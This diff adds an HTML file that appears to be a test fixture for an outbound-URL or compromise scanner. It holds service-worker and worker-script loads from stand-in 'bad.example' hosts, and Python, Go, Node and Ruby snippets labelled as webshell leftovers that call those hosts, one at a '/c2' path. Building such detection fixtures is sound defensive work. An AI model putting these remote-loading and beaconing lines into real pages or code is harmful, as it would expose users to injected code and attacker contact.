@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>SW + multi-lang IR dump</title>
+  <script type="application/ld+json">
+  {
+    "@context": "https://schema.org",
+    "@type": "WebPage",
+    "name": "compromised",
+    "image": "https://jsonld-image.bad.example/og.jpg",
+    "thumbnailUrl": "https://jsonld-thumb.bad.example/t.png",
+    "contentUrl": "https://jsonld-content.bad.example/c.bin",
+    "sameAs": "https://jsonld-same.bad.example/profile"
+  }
+  </script>
+  <script>
+    navigator.serviceWorker.register("https://sw-reg.bad.example/sw.js");
+    importScripts("https://sw-import.bad.example/worker-payload.js");
+    new Worker("https://sw-worker.bad.example/w.js");
+    new SharedWorker("https://sw-shared.bad.example/shared.js");
+  </script>
+</head>
+<body>
+<!-- Python webshell leftovers -->
+<pre>
+import requests
+requests.get("https://py-req.bad.example/c2")
+import urllib.request
+urllib.request.urlopen("https://py-urlopen.bad.example/x")
+import httpx
+httpx.get("https://py-httpx.bad.example/h")
+</pre>
+<!-- Go leftover -->
+<pre>
+resp, _ := http.Get("https://go-http.bad.example/g")
+_ = http.Post("https://go-post.bad.example/p", "text/plain", nil)
+</pre>
+<!-- Node leftover -->
+<pre>
+const got = require('got');
+got("https://node-got.bad.example/n");
+require('https').get("https://node-https.bad.example/i");
+</pre>
+<!-- Ruby leftover -->
+<pre>
+Net::HTTP.get("https://rb-nethttp.bad.example/r")
+open("https://rb-open.bad.example/o")
+</pre>
+<!-- Bare CSS dump outside style -->
+@import url("https://css-bare.bad.example/out.css");
+</body>
+</html>
